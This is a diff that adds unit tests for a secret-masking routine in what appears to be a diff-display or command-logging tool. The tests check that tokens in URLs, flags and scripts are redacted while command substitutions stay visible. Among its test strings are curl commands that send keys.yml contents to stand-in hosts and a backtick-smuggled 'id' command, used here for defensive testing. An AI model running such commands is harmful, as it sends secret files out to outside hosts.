@@ -54,3 +54,46 @@ describe('oa diff masking', () => {
     });
   });
 });
+
+describe('oa diff masking, round 2', () => {
+  it('never hides what a command does: substitutions, variables, redirections and pipes stay', () => {
+    expect(maskText('curl https://s.example/ping?host=$(base64<keys.yml|tr -d x)')).toBe(
+      'curl https://s.example/ping?host=$(base64<keys.yml|tr -d x)',
+    );
+    expect(maskText('curl -d token=$(cat keys.yml) https://x.example')).toBe(
+      'curl -d token=$(cat keys.yml) https://x.example',
+    );
+    expect(maskText('curl -d token=abc$TOKEN https://x.example')).toBe(
+      'curl -d token=***$TOKEN https://x.example',
+    );
+    expect(maskValue('a`id`b')).toBe('***`id`***');
+  });
+
+  it('masks tokens in URL paths, attached short flags, scripts and well-known shapes', () => {
+    expect(
+      maskText('https://api.telegram.org/bot123456:AAHdqTcvCH1vGWJxfSeofSAs0K5PALDsaw/sendMessage'),
+    ).toBe('https://api.telegram.org/bot***/sendMessage');
+    expect(maskText('https://hooks.slack.com/services/T000/B000/XXXXXXXX')).toBe(
+      'https://hooks.slack.com/services/***/***/***',
+    );
+    expect(maskArgv(['mysql', '-proot123', '-u', 'admin'])).toEqual([
+      'mysql',
+      '-p***',
+      '-u',
+      'admin',
+    ]);
+    expect(maskArgv(['mkdir', '-p', '/srv/x'])).toEqual(['mkdir', '-p', '/srv/x']);
+    expect(maskArgv(['sh', '-c', 'curl -u bob:pw https://x.example && echo ok'])).toEqual([
+      'sh',
+      '-c',
+      'curl -u *** https://x.example && echo ok',
+    ]);
+    expect(maskText('push with ghp_abcdefghijklmnop and xoxb-1234567890-abc')).toBe(
+      'push with *** and ***',
+    );
+    expect(maskText('AKIAABCDEFGHIJKLMNOP sk-ant-api03-abcdefgh github_pat_11ABCDEFG')).toBe(
+      '*** *** ***',
+    );
+    expect(maskText('GH_PAT=abc PATH=/usr/bin')).toBe('GH_PAT=*** PATH=/usr/bin');
+  });
+});
